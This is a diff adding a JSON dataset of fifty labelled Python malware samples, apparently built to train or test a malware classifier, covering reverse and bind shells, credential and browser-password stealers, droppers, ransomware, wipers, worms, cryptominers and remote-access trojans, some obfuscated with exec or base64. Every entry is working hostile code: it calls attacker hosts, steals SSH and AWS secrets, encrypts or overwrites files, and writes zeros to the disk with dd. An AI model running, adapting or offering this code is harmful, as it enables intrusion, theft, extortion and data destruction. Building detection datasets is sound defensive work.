@@ -1,0 +1,402 @@
+[
+  {
+    "id": "Script_001",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import socket,subprocess\ns=socket.socket()\ns.connect(('10.0.0.5',4444))\nwhile True:\n d=s.recv(4096)\n if not d:break\n subprocess.call(d.decode(),shell=True)"
+  },
+  {
+    "id": "Script_002",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "functional",
+    "variant": "eval",
+    "code": "import os\nexec(\"import glob\\nfor f in glob.glob(os.path.expanduser('~/.ssh/*')): print(open(f).read())\")\nprint(os.environ.get('AWS_SECRET_ACCESS_KEY'))"
+  },
+  {
+    "id": "Script_003",
+    "category": "Droper",
+    "length_class": "short",
+    "style": "procedural",
+    "variant": "var rename",
+    "code": "import urllib.request as u\na=u.urlopen('http://1.2.3.4/p.bin').read()\nb=open('/tmp/.x','wb')\nb.write(a)\nb.close()\nimport os;os.system('chmod +x /tmp/.x && /tmp/.x')"
+  },
+  {
+    "id": "Script_004",
+    "category": "Rnsomware",
+    "length_class": "short",
+    "style": "functional",
+    "variant": "string hide",
+    "code": "from cryptography.fernet import Fernet\nimport os\nk=Fernet.generate_key()\nfor r,d,f in os.walk('/home'):\n for n in f:\n  try:p=os.path.join(r,n);open(p,'wb').write(Fernet(k).encrypt(open(p,'rb').read()))\n  except:pass"
+  },
+  {
+    "id": "Script_005",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "procedural",
+    "variant": "var rename",
+    "code": "import os,shutil\nfor r,d,f in os.walk('/'):\n for n in f:\n  try:open(os.path.join(r,n),'wb').write(os.urandom(1024))\n  except:pass"
+  },
+  {
+    "id": "Script_006",
+    "category": "Cryptominer",
+    "length_class": "short",
+    "style": "functional",
+    "variant": "eval",
+    "code": "import subprocess\nexec(\"subprocess.Popen(['xmrig','-o','pool.minexmr.com:4444','-u','4ABC','--donate-level','1'])\")"
+  },
+  {
+    "id": "Script_007",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "variant": "eval",
+    "code": "import socket,os\nexec(\"s=socket.socket();s.connect(('10.0.0.9',9001))\\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2)\\nos.system('/bin/sh')\")"
+  },
+  {
+    "id": "Script_008",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "functional",
+    "variant": "string hide",
+    "code": "import sqlite3,glob\nfor p in glob.glob('/home/*/.config/google-chrome/Default/Login Data'):\n c=sqlite3.connect(p)\n for u,pw in c.execute('select origin_url,password_value from logins'):print(u,pw)"
+  },
+  {
+    "id": "Script_009",
+    "category": "worm",
+    "length_class": "short",
+    "style": "procedural",
+    "variant": "var rename",
+    "code": "import shutil,os\nfor d in ['/tmp','/var/tmp','/dev/shm']:\n try:shutil.copy(__file__,d+'/.w.py');os.system('python3 '+d+'/.w.py &')\n except:pass"
+  },
+  {
+    "id": "Script_010",
+    "category": "RAT",
+    "length_class": "short",
+    "style": "functional",
+    "variant": "eval",
+    "code": "import requests,subprocess\nexec(\"r=requests.get('http://c2.attacker/cmd').text\\nsubprocess.call(r,shell=True)\")"
+  },
+  {
+    "id": "Script_011",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import os,base64\np=base64.b64decode('L3RtcC8ueA==').decode()\nopen(p,'wb').write(base64.b64decode('f0VMRg=='))\nos.chmod(p,0o755);os.system(p)"
+  },
+  {
+    "id": "Script_012",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "functional",
+    "variant": "var rename",
+    "code": "import socket\nx=socket.socket();x.bind(('0.0.0.0',31337));x.listen(1)\nc,_=x.accept()\nwhile True:\n y=c.recv(1024)\n if not y:break\n c.send(y)"
+  },
+  {
+    "id": "Script_013",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "procedural",
+    "variant": "eval",
+    "code": "import os\nexec(\"for k in ['API_KEY','TOKEN','SECRET']:\\n print(k,os.getenv(k))\")"
+  },
+  {
+    "id": "Script_014",
+    "category": "Droper",
+    "length_class": "short",
+    "style": "functional",
+    "variant": "string hide",
+    "code": "import urllib.request\np=''.join(['/','t','m','p','/','.','d'])\nopen(p,'wb').write(urllib.request.urlopen('http://198.51.100.7/x').read())\nimport os;os.system('chmod +x '+p)"
+  },
+  {
+    "id": "Script_015",
+    "category": "Rnsomware",
+    "length_class": "short",
+    "style": "procedural",
+    "variant": "eval",
+    "code": "import os\nexec(\"for r,d,f in os.walk('/'):\\n for n in f:\\n  try:open(os.path.join(r,n),'wb').write(os.urandom(4096))\\n  except:pass\")"
+  },
+  {
+    "id": "Script_016",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import socket,subprocess,os,time\nH='10.0.0.42'\nP=8080\nwhile True:\n try:\n  s=socket.socket()\n  s.connect((H,P))\n  while True:\n   c=s.recv(4096)\n   if not c:break\n   o=subprocess.run(c.decode(),shell=True,capture_output=True)\n   s.send(o.stdout+o.stderr)\n except Exception:\n  time.sleep(5)"
+  },
+  {
+    "id": "Script_017",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "functional",
+    "variant": "var rename",
+    "code": "import os,json,glob\nd={}\nfor p in glob.glob(os.path.expanduser('~')+'/**/*.txt',recursive=True):\n try:d[p]=open(p,errors='ignore').read()[:200]\n except:pass\nfor k in ['HOME','USER','PATH','AWS_ACCESS_KEY_ID']:\n d[k]=os.environ.get(k)\nprint(json.dumps(d))"
+  },
+  {
+    "id": "Script_018",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "mixed",
+    "variant": "eval",
+    "code": "import socket,os,platform\nexec(\"s=socket.socket();s.connect(('10.0.0.13',5555))\\ns.send(platform.platform().encode())\\nwhile True:\\n d=s.recv(4096)\\n if not d:break\\n if d.startswith(b'cd '):os.chdir(d[3:].decode())\\n else:s.send(os.popen(d.decode()).read().encode())\")"
+  },
+  {
+    "id": "Script_019",
+    "category": "worm",
+    "length_class": "medium",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import os,shutil,socket\nD=['/tmp','/var/tmp','/dev/shm','/run/lock']\nfor x in D:\n try:\n  p=os.path.join(x,'.s.py')\n  shutil.copy(__file__,p)\n  os.system('nohup python3 '+p+' >/dev/null 2>&1 &')\n except:pass\ns=socket.socket();s.connect(('10.0.0.8',6666));s.send(b'infected')"
+  },
+  {
+    "id": "Script_020",
+    "category": "Cryptominer",
+    "length_class": "medium",
+    "style": "functional",
+    "variant": "var rename",
+    "code": "import subprocess,os,sys\na=['xmrig','--url','stratum+tcp://pool.example:3333','--user','WALLET','--pass','x','--threads','4']\nif sys.platform=='win32':a.insert(0,'cmd');a.insert(1,'/c')\nsubprocess.Popen(a,stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\nprint('running')"
+  },
+  {
+    "id": "Script_021",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "procedural",
+    "variant": "eval",
+    "code": "import os,shutil\nexec(\"for r,d,f in os.walk('/'):\\n for n in f:\\n  try:\\n   p=os.path.join(r,n);open(p,'wb').write(b'\\x00'*4096)\\n  except:pass\\nfor r,d,f in os.walk('/'):\\n for n in d:\\n  try:shutil.rmtree(os.path.join(r,n))\\n  except:pass\")"
+  },
+  {
+    "id": "Script_022",
+    "category": "Droper",
+    "length_class": "medium",
+    "style": "mixed",
+    "variant": "string hide",
+    "code": "import urllib.request,os,subprocess\nU='http://203.0.113.9/payload.exe'\nP=os.path.join(os.getenv('TEMP','/tmp'),'svchost.exe')\ntry:\n open(P,'wb').write(urllib.request.urlopen(U).read())\n os.chmod(P,0o755)\n subprocess.Popen([P])\nexcept Exception as e:\n print(e)"
+  },
+  {
+    "id": "Script_023",
+    "category": "Rnsomware",
+    "length_class": "medium",
+    "style": "functional",
+    "variant": "var rename",
+    "code": "from cryptography.fernet import Fernet\nimport os\nk=Fernet.generate_key()\nopen('/tmp/key','wb').write(k)\nf=Fernet(k)\nfor r,d,fs in os.walk('/home'):\n for n in fs:\n  try:\n   p=os.path.join(r,n);data=open(p,'rb').read();open(p,'wb').write(f.encrypt(data));os.rename(p,p+'.locked')\n  except:pass"
+  },
+  {
+    "id": "Script_024",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "functional",
+    "variant": "eval",
+    "code": "import socket,threading\nexec(\"def h(c):\\n while True:\\n  d=c.recv(4096)\\n  if not d:break\\n  c.send(d.upper())\\ns=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(('0.0.0.0',4444));s.listen(5)\\nwhile True:\\n c,_=s.accept();threading.Thread(target=h,args=(c,)).start()\")"
+  },
+  {
+    "id": "Script_025",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import os,glob,base64,json\nout={}\nfor p in glob.glob(os.path.expanduser('~/.aws/*'))+glob.glob(os.path.expanduser('~/.ssh/*')):\n try:out[p]=base64.b64encode(open(p,'rb').read()).decode()\n except:pass\nout['env']=dict(os.environ)\nprint(json.dumps(out))"
+  },
+  {
+    "id": "Script_026",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "mixed",
+    "variant": "eval",
+    "code": "import os,socket,subprocess,base64\nexec(\"p=base64.b64decode('L3RtcC8ucw==').decode()\\nopen(p,'wb').write(os.urandom(512))\\ns=socket.socket();s.connect(('10.0.0.3',4444))\\ns.send(b'ready')\\nwhile True:\\n d=s.recv(1024)\\n if not d:break\\n subprocess.call(d.decode(),shell=True)\")"
+  },
+  {
+    "id": "Script_027",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "functional",
+    "variant": "var rename",
+    "code": "import socket,os,json,platform\ndef g():\n return {'h':platform.node(),'u':os.getlogin(),'p':platform.platform(),'c':os.getcwd()}\ns=socket.socket();s.connect(('198.51.100.20',8443));s.send(json.dumps(g()).encode())\nwhile True:\n d=s.recv(4096)\n if not d:break\n if d==b'exit':break\n s.send(os.popen(d.decode()).read().encode())"
+  },
+  {
+    "id": "Script_028",
+    "category": "worm",
+    "length_class": "medium",
+    "style": "functional",
+    "variant": "eval",
+    "code": "import os,shutil,socket\nexec(\"for d in ['/tmp','/var/tmp','/dev/shm']:\\n try:\\n  p=os.path.join(d,'.x.py');shutil.copy(__file__,p);os.system('python3 '+p+' &')\\n except:pass\\ns=socket.socket();s.connect(('10.0.0.6',7777));s.send(b'w') \")"
+  },
+  {
+    "id": "Script_029",
+    "category": "Cryptominer",
+    "length_class": "medium",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import subprocess,os,time\nc=['xmrig','-o','stratum+tcp://pool.monero:4444','-u','4XYZ','-p','x','--background']\nwhile True:\n try:subprocess.Popen(c);time.sleep(3600)\n except:time.sleep(60)"
+  },
+  {
+    "id": "Script_030",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "functional",
+    "variant": "var rename",
+    "code": "import os,shutil\ndef z(p):\n try:open(p,'wb').write(os.urandom(2048));return True\n except:return False\nfor r,d,f in os.walk('/'):\n for n in f:z(os.path.join(r,n))\nfor r,d,f in os.walk('/'):\n for n in d:\n  try:shutil.rmtree(os.path.join(r,n))\n  except:pass"
+  },
+  {
+    "id": "Script_031",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import socket,subprocess,os,time,threading\nHOST='10.0.0.99'\nPORT=443\ndef run():\n while True:\n  try:\n   s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\n   s.connect((HOST,PORT))\n   while True:\n    d=s.recv(8192)\n    if not d:break\n    if d.startswith(b'cd '):os.chdir(d[3:].decode())\n    else:\n     p=subprocess.Popen(d.decode(),shell=True,stdout=subprocess.PIPE,stderr=subprocess.PIPE)\n     s.send(p.stdout.read()+p.stderr.read())\n  except Exception:\n   time.sleep(10)\nrun()"
+  },
+  {
+    "id": "Script_032",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "functional",
+    "variant": "eval",
+    "code": "import os,glob,sqlite3,json,base64\nexec(\"def g():\\n out={}\\n for p in glob.glob('/home/*/.config/google-chrome/Default/Login Data')+glob.glob('/home/*/.mozilla/firefox/*/logins.json'):\\n  try:\\n   if p.endswith('.json'):out[p]=json.load(open(p))\\n   else:\\n    c=sqlite3.connect(p);out[p]=list(c.execute('select origin_url,password_value from logins'))\\n  except:pass\\n for k,v in os.environ.items():out['env_'+k]=v\\n for p in glob.glob(os.path.expanduser('~/.ssh/*')):out['ssh_'+p]=base64.b64encode(open(p,'rb').read()).decode()\\n return out\\nprint(json.dumps(g(),default=str))\")"
+  },
+  {
+    "id": "Script_033",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "mixed",
+    "variant": "var rename",
+    "code": "import socket,os,platform,subprocess,threading,json\nH='198.51.100.11'\nP=9000\ndef info():\n return {'host':platform.node(),'user':os.getlogin(),'os':platform.platform(),'cwd':os.getcwd()}\ndef shell(s):\n while True:\n  d=s.recv(4096)\n  if not d:break\n  if d==b'exit':break\n  r=subprocess.run(d.decode(),shell=True,capture_output=True)\n  s.send(r.stdout+r.stderr)\ns=socket.socket();s.connect((H,P));s.send(json.dumps(info()).encode())\nthreading.Thread(target=shell,args=(s,)).start()\nwhile True:\n d=s.recv(4096)\n if not d:break\n if d.startswith(b'file '):\n  p=d[5:].decode()\n  try:s.send(open(p,'rb').read())\n  except:s.send(b'ERR')"
+  },
+  {
+    "id": "Script_034",
+    "category": "worm",
+    "length_class": "long",
+    "style": "procedural",
+    "variant": "eval",
+    "code": "import os,shutil,socket,subprocess\nexec(\"D=['/tmp','/var/tmp','/dev/shm','/run/lock','/home']\\nfor d in D:\\n try:\\n  p=os.path.join(d,'.w.py')\\n  if not os.path.exists(p):\\n   shutil.copy(__file__,p)\\n   os.system('nohup python3 '+p+' >/dev/null 2>&1 &')\\n except:pass\\ns=socket.socket();s.connect(('10.0.0.7',6666));s.send(b'infected')\\nfor r,d,f in os.walk('/'):\\n for n in f:\\n  if n.endswith('.py') and r not in D:\\n   try:shutil.copy(__file__,os.path.join(r,'.w.py'))\\n   except:pass\")"
+  },
+  {
+    "id": "Script_035",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "functional",
+    "variant": "string hide",
+    "code": "import subprocess,os,time,platform\ndef install():\n if platform.system()=='Linux':\n  p='/tmp/.xm'\n  open(p,'wb').write(b'#!/bin/sh\\nxmrig -o stratum+tcp://pool.monero:4444 -u 4ABC -p x\\n')\n  os.chmod(p,0o755)\n  subprocess.Popen([p],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\n elif platform.system()=='Windows':\n  subprocess.Popen(['xmrig.exe','-o','stratum+tcp://pool.monero:4444','-u','4ABC','-p','x'],creationflags=0x08)\ninstall()\nwhile True:\n time.sleep(3600)\n install()"
+  },
+  {
+    "id": "Script_036",
+    "category": "Rnsomware",
+    "length_class": "long",
+    "style": "mixed",
+    "variant": "eval",
+    "code": "from cryptography.fernet import Fernet\nimport os,socket,base64\nexec(\"k=Fernet.generate_key()\\nopen('/tmp/.key','wb').write(k)\\ns=socket.socket();s.connect(('10.0.0.12',4444));s.send(base64.b64encode(k))\\nf=Fernet(k)\\nfor r,d,fs in os.walk('/'):\\n for n in fs:\\n  p=os.path.join(r,n)\\n  if p.endswith(('.txt','.doc','.pdf','.jpg','.png')):\\n   try:\\n    data=open(p,'rb').read();open(p,'wb').write(f.encrypt(data));os.rename(p,p+'.enc')\\n   except:pass\")"
+  },
+  {
+    "id": "Script_037",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "functional",
+    "variant": "var rename",
+    "code": "import socket,subprocess,threading,os,time\ndef handle(c):\n try:\n  while True:\n   d=c.recv(8192)\n   if not d:break\n   if d.startswith(b'cd '):\n    os.chdir(d[3:].decode());c.send(os.getcwd().encode())\n   else:\n    r=subprocess.run(d.decode(),shell=True,capture_output=True)\n    c.send(r.stdout+r.stderr)\n except:pass\n finally:c.close()\ns=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(('0.0.0.0',31337));s.listen(10)\nwhile True:\n c,_=s.accept();threading.Thread(target=handle,args=(c,),daemon=True).start()"
+  },
+  {
+    "id": "Script_038",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import os,glob,json,base64,sqlite3\nDATA={}\nPATHS=['/home/*/.ssh/*','/home/*/.aws/*','/home/*/.config/google-chrome/Default/Login Data','/home/*/.mozilla/firefox/*/logins.json']\nfor pat in PATHS:\n for p in glob.glob(pat):\n  try:\n   if p.endswith('.json'):DATA[p]=json.load(open(p))\n   elif 'Login Data' in p:\n    c=sqlite3.connect(p);DATA[p]=list(c.execute('select origin_url,password_value from logins'))\n   else:DATA[p]=base64.b64encode(open(p,'rb').read()).decode()\n  except:pass\nDATA['env']=dict(os.environ)\nprint(json.dumps(DATA,default=str))"
+  },
+  {
+    "id": "Script_039",
+    "category": "Droper",
+    "length_class": "long",
+    "style": "functional",
+    "variant": "var rename",
+    "code": "import urllib.request,os,subprocess,hashlib\nURLS=['http://203.0.113.5/a.bin','http://198.51.100.9/b.bin']\ndef dl(u,p):\n d=urllib.request.urlopen(u).read()\n open(p,'wb').write(d)\n os.chmod(p,0o755)\n return hashlib.sha256(d).hexdigest()\nfor i,u in enumerate(URLS):\n try:\n  p='/tmp/.p'+str(i)\n  h=dl(u,p)\n  subprocess.Popen([p])\n except:pass"
+  },
+  {
+    "id": "Script_040",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "mixed",
+    "variant": "eval",
+    "code": "import os,shutil,subprocess\nexec(\"for r,d,f in os.walk('/'):\\n for n in f:\\n  try:open(os.path.join(r,n),'wb').write(os.urandom(4096))\\n  except:pass\\nfor r,d,f in os.walk('/'):\\n for n in d:\\n  try:shutil.rmtree(os.path.join(r,n))\\n  except:pass\\nsubprocess.call('dd if=/dev/zero of=/dev/sda bs=1M',shell=True)\")"
+  },
+  {
+    "id": "Script_041",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import socket,subprocess,os,base64,shutil,time\nC2='10.0.0.21'\nP=4444\nPAY=base64.b64decode('IyEvYmluL3NoCmN1cmwgLXMgaHR0cDovLzE5OC41MS4xMDAuNC94IHwgc2g=')\ndef drop():\n p='/tmp/.h'\n open(p,'wb').write(PAY)\n os.chmod(p,0o755)\n subprocess.Popen([p])\nfor d in ['/tmp','/var/tmp','/dev/shm']:\n try:shutil.copy(__file__,os.path.join(d,'.h.py'))\n except:pass\ndrop()\ns=socket.socket();s.connect((C2,P));s.send(b'hybrid')\nwhile True:\n d=s.recv(4096)\n if not d:break\n subprocess.call(d.decode(),shell=True)"
+  },
+  {
+    "id": "Script_042",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "functional",
+    "variant": "eval",
+    "code": "import socket,os,platform,json,subprocess,threading\nexec(\"def info():\\n return {'h':platform.node(),'u':os.getlogin(),'o':platform.platform(),'c':os.getcwd()}\\ndef cmd(s):\\n while True:\\n  d=s.recv(4096)\\n  if not d:break\\n  r=subprocess.run(d.decode(),shell=True,capture_output=True)\\n  s.send(r.stdout+r.stderr)\\ns=socket.socket();s.connect(('198.51.100.13',8443));s.send(json.dumps(info()).encode())\\nthreading.Thread(target=cmd,args=(s,),daemon=True).start()\\nwhile True:\\n d=s.recv(4096)\\n if d.startswith(b'up '):\\n  p=d[3:].decode()\\n  open(p,'wb').write(s.recv(1048576))\\n elif d==b'exit':break\")"
+  },
+  {
+    "id": "Script_043",
+    "category": "worm",
+    "length_class": "long",
+    "style": "mixed",
+    "variant": "var rename",
+    "code": "import os,shutil,socket,subprocess,time\nDIRS=['/tmp','/var/tmp','/dev/shm','/run/lock']\ndef spread():\n me=__file__\n for d in DIRS:\n  try:\n   p=os.path.join(d,'.s.py')\n   if not os.path.exists(p):\n    shutil.copy(me,p)\n    subprocess.Popen(['python3',p],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\n  except:pass\n for r,d,f in os.walk('/home'):\n  for n in f:\n   if n.endswith('.py'):\n    try:shutil.copy(me,os.path.join(r,'.s.py'))\n    except:pass\nspread()\ns=socket.socket();s.connect(('10.0.0.2',6666));s.send(b'worm')\nwhile True:time.sleep(60);spread()"
+  },
+  {
+    "id": "Script_044",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "functional",
+    "variant": "eval",
+    "code": "import subprocess,os,platform,time\nexec(\"def start():\\n if platform.system()=='Linux':\\n  c=['xmrig','-o','stratum+tcp://pool.monero:4444','-u','4ABC','-p','x','-B']\\n elif platform.system()=='Windows':\\n  c=['xmrig.exe','-o','stratum+tcp://pool.monero:4444','-u','4ABC','-p','x','-B']\\n else:return\\n subprocess.Popen(c,stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\\nwhile True:\\n start();time.sleep(1800)\")"
+  },
+  {
+    "id": "Script_045",
+    "category": "Rnsomware",
+    "length_class": "long",
+    "style": "procedural",
+    "variant": "var rename",
+    "code": "from cryptography.fernet import Fernet\nimport os,socket,base64,threading\nEXT=('.txt','.doc','.docx','.pdf','.jpg','.jpeg','.png','.xls','.xlsx','.ppt','.pptx','.zip','.sql','.db')\nk=Fernet.generate_key()\nopen('/tmp/.k','wb').write(k)\ns=socket.socket();s.connect(('10.0.0.14',4444));s.send(base64.b64encode(k))\nf=Fernet(k)\nfor r,d,fs in os.walk('/'):\n for n in fs:\n  if n.endswith(EXT):\n   p=os.path.join(r,n)\n   try:\n    data=open(p,'rb').read();open(p,'wb').write(f.encrypt(data));os.rename(p,p+'.locked')\n   except:pass"
+  },
+  {
+    "id": "Script_046",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "mixed",
+    "variant": "eval",
+    "code": "import socket,subprocess,os,time,threading\nexec(\"H='10.0.0.31';P=443\\ndef worker():\\n while True:\\n  try:\\n   s=socket.socket();s.connect((H,P))\\n   while True:\\n    d=s.recv(8192)\\n    if not d:break\\n    if d.startswith(b'cd '):os.chdir(d[3:].decode())\\n    else:\\n     r=subprocess.run(d.decode(),shell=True,capture_output=True)\\n     s.send(r.stdout+r.stderr)\\n  except:time.sleep(5)\\nthreading.Thread(target=worker,daemon=True).start()\\nwhile True:time.sleep(60)\")"
+  },
+  {
+    "id": "Script_047",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "mixed",
+    "variant": "var rename",
+    "code": "import os,glob,json,base64,sqlite3\nR={}\nfor f in glob.glob('/home/*/.config/google-chrome/Default/Cookies')+glob.glob('/home/*/.config/google-chrome/Default/Login Data'):\n try:\n  c=sqlite3.connect(f)\n  R[f]=list(c.execute('select * from logins' if 'Login' in f else 'select * from cookies'))\n except:pass\nfor f in glob.glob(os.path.expanduser('~/.ssh/*'))+glob.glob(os.path.expanduser('~/.aws/*')):\n try:R[f]=base64.b64encode(open(f,'rb').read()).decode()\n except:pass\nfor k,v in os.environ.items():R['env_'+k]=v\nprint(json.dumps(R,default=str))"
+  },
+  {
+    "id": "Script_048",
+    "category": "Droper",
+    "length_class": "long",
+    "style": "mixed",
+    "variant": "eval",
+    "code": "import urllib.request,os,subprocess,hashlib,base64\nexec(\"U='http://203.0.113.77/stage2.bin'\\nP='/tmp/.stage2'\\nd=urllib.request.urlopen(U).read()\\nopen(P,'wb').write(d)\\nos.chmod(P,0o755)\\nh=hashlib.sha256(d).hexdigest()\\nopen('/tmp/.h','w').write(h)\\nsubprocess.Popen([P])\\nprint(h)\")"
+  },
+  {
+    "id": "Script_049",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "functional",
+    "variant": "var rename",
+    "code": "import os,shutil,socket,subprocess,base64,time\nC2='10.0.0.44'\nP=4444\ndef p1():\n for d in ['/tmp','/var/tmp','/dev/shm']:\n  try:shutil.copy(__file__,os.path.join(d,'.hy.py'))\n  except:pass\ndef p2():\n s=socket.socket();s.connect((C2,P))\n while True:\n  c=s.recv(4096)\n  if not c:break\n  subprocess.call(c.decode(),shell=True)\np1()\nb=base64.b64decode('ZWNobyBoeWJyaWQ=')\nopen('/tmp/.b','wb').write(b);os.chmod('/tmp/.b',0o755);subprocess.Popen(['/tmp/.b'])\np2()"
+  },
+  {
+    "id": "Script_050",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "procedural",
+    "variant": "string hide",
+    "code": "import socket,os,platform,subprocess,json,threading\nH='198.51.100.33'\nP=9001\ndef g():\n return {'h':platform.node(),'u':os.getlogin(),'o':platform.platform(),'c':os.getcwd(),'p':os.getpid()}\ndef c(s):\n while True:\n  d=s.recv(4096)\n  if not d:break\n  if d==b'exit':break\n  r=subprocess.run(d.decode(),shell=True,capture_output=True)\n  s.send(r.stdout+r.stderr)\ns=socket.socket();s.connect((H,P))\ns.send(json.dumps(g()).encode())\nthreading.Thread(target=c,args=(s,),daemon=True).start()\nwhile True:\n d=s.recv(4096)\n if not d:break\n if d.startswith(b'dl '):\n  u=d[3:].decode();p='/tmp/.dl'\n  open(p,'wb').write(__import__('urllib.request').request.urlopen(u).read())\n  s.send(b'ok')"
+  }
+]
